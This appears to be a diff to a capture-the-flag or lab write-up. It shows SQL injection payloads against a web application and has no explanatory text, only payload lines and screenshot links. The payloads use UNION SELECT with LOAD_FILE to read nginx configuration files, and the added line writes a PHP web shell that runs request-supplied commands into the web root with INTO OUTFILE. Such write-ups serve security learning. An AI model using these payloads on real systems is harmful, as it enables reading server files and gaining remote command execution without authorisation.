@@ -19,3 +19,6 @@ cn') union select 1,2,LOAD_FILE("/etc/nginx/nginx.conf"),4-- -
 <img width="1417" height="552" alt="image" src="https://github.com/user-attachments/assets/f6cb6c49-a7dc-4644-99c7-642dc60c409c" />
 cn') union select 1,2,LOAD_FILE("/etc/nginx/sites-enabled/default"),4-- -
 <img width="1416" height="263" alt="image" src="https://github.com/user-attachments/assets/c0af5783-fad0-4112-8193-251f7184551b" />
+cn') union select "","",'<?php system($_REQUEST[0]); ?>',"" into outfile '/var/www/chattr-prod/shell.php'-- -
+<img width="1011" height="219" alt="image" src="https://github.com/user-attachments/assets/22810baf-1500-4821-b34b-a51a4431fbab" />
+<img width="1094" height="216" alt="image" src="https://github.com/user-attachments/assets/a36f523f-32f0-4da7-a1b0-347889999a6f" />
